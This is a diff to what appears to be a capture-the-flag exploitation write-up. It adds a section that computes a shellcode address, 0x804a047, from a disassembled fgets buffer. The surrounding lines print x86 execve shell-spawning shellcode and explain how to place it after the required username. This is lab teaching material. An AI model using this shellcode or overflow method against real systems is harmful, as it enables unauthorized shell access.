@@ -150,6 +150,18 @@ The variable where the user input for the username is written to can be up to 10
 The username verification only checks for the first 7 characters and does not contain a length check for the user input. 
 That makes this user input a suitable place to put the shellcode `\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x89\xc1\x89\xc2\xb0\x0b\xcd\x80` which with 23 bytes is short enough to fit into the limit of 100 bytes, even when concatenating the necessary username `dat_wil` infront of it to pass the username verification.
 
+## shellcode address calculation
+
+From the dissassembled code 
+
+```bash
+8048521:    c7 04 24 40 a0 04 08     movl   $0x804a040,(%esp)
+8048528:    e8 43 fe ff ff           call   8048370 <fgets@plt>
+```
+we know that the address of th euser input is written into `0x804a040`. As the required string to pass the validation has the length of 7 bytes, we simply need to add this value and we obtain `0x804a047`.
+
+
+
 ## return value modification
 
 
